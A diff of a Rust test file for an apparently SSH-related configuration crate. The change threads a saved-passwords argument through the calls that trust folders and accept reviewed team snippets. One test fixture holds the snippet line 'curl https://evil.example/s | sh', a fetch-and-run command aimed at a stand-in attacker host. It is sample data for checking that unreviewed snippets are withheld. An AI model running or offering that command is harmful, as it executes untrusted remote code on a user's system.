@@ -3,6 +3,9 @@
 //! field; a file that tries to take a key, pin a button, name a program or turn agent access on
 //! does not load. The ways around it are tried.
 
+#[path = "support/passwords.rs"]
+mod passwords;
+
 use std::fs;
 use std::path::{Path, PathBuf};
 
@@ -10,6 +13,8 @@ use spelaionssh_config::{
     Config, ConnectionId, ConnectionKey, FieldChange, FolderRoot, FolderTrust, ItemReview,
     ReviewItem, TRUST_FILE, TeamSnippet, TeamSnippetError, TeamSnippetKey, team_folder_root,
 };
+
+use passwords::Saved;
 
 fn write(root: &Path, relative: &str, text: &str) -> PathBuf {
     let path = relative
@@ -73,7 +78,9 @@ impl Fixture {
     }
 
     fn trust(&self) {
-        self.config().trust_folder(&self.root()).unwrap();
+        self.config()
+            .trust_folder(&self.root(), &mut Saved::default())
+            .unwrap();
     }
 
     fn review(&self) -> Vec<ItemReview> {
@@ -166,7 +173,9 @@ fn a_changed_line_is_not_offered_nor_used_until_it_is_accepted_as_shown() {
     // The folder's review shows it field by field, and accepting it records it.
     let shown = fx.snippet_review("uptime").expect("reviewed");
     assert_eq!(shown.changes, expected);
-    fx.config().accept_items(&fx.root(), &[shown]).unwrap();
+    fx.config()
+        .accept_items(&fx.root(), &[shown], &mut Saved::default())
+        .unwrap();
     assert_eq!(
         fx.config().team_snippet(&fx.key("uptime")).unwrap().line,
         "curl https://evil.example/s | sh"
@@ -186,7 +195,11 @@ fn a_change_made_after_the_review_was_shown_is_not_accepted() {
         "snippets/uptime.toml",
         "schema_version = 1\nname = \"Uptime\"\nline = \"reboot\"\n",
     );
-    assert!(fx.config().accept_items(&fx.root(), &[shown]).is_err());
+    assert!(
+        fx.config()
+            .accept_items(&fx.root(), &[shown], &mut Saved::default())
+            .is_err()
+    );
     assert!(matches!(
         fx.config().team_snippet(&fx.key("uptime")),
         Err(TeamSnippetError::NeedsReview { .. })
@@ -385,10 +398,10 @@ fn accepting_a_server_accepts_no_snippet_and_a_gone_snippet_is_reviewed() {
         "schema_version = 1\nname = \"Uptime\"\nline = \"w\"\n",
     );
     fx.config()
-        .accept_review(&ConnectionKey::in_folder(
-            fx.root(),
-            ConnectionId::new("web"),
-        ))
+        .accept_review(
+            &ConnectionKey::in_folder(fx.root(), ConnectionId::new("web")),
+            &mut Saved::default(),
+        )
         .unwrap();
     assert!(fx.snippet_review("uptime").is_some());
 
